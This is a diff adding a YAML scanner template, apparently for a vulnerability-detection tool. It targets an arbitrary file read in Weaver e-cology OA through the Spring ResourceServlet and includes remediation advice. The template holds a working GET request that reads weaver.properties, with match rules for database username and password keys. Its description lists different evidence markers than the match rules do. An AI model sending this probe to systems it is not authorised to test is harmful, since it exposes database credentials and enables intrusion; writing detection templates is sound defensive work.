@@ -1,0 +1,80 @@
+Checked: false
+Id: 2
+VulnIde: vuln-Tss-0234
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /weaver/org.springframework.web.servlet.ResourceServlet?resource=/WEB-INF/prop/weaver.properties
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains_all
+    Content: |
+      ecology.user
+      ecology.password
+      ecology.maxconn
+      ecology.url
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - spring
+  - weaver
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微-OA系统ResourceServlet接口任意文件读取漏洞
+    Description: |-
+      ```
+      GET /weaver/org.springframework.web.servlet.ResourceServlet?resource=/WEB-INF/prop/weaver.properties HTTP/1.1
+      ```
+      响应体出现 `=`、`\u`（properties 键值行）——文件内容被读出来了，是硬证据。
+      只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 指纹：app="泛微-OA(e-cology)"
+  en:
+    Name: Weaver OA ResourceServlet Interface Arbitrary File Read Vulnerability
+    Description: |-
+      ```
+      GET /weaver/org.springframework.web.servlet.ResourceServlet?resource=/WEB-INF/prop/weaver.properties HTTP/1.1
+      ```
+      The response body contains `=` and `\u` (properties key-value lines) — file content has been read out, which is hard evidence.
+      Read-only, no writes, no side effects; does not match when the target normalizes the path or a WAF intercepts the request; if the requested file name does not match the signature (for example, a different file is actually read), please add Content according to the target file.
+    Solution: Validate file path parameters against a whitelist and normalize them (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: 'Fingerprint: app="泛微-OA(e-cology)"'
+PocType: yaml
+AddTime: 2026-10-23T11:16:53.106644+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: 3357273b70f4071ace90b4706ee68dc1
+Vip: 0
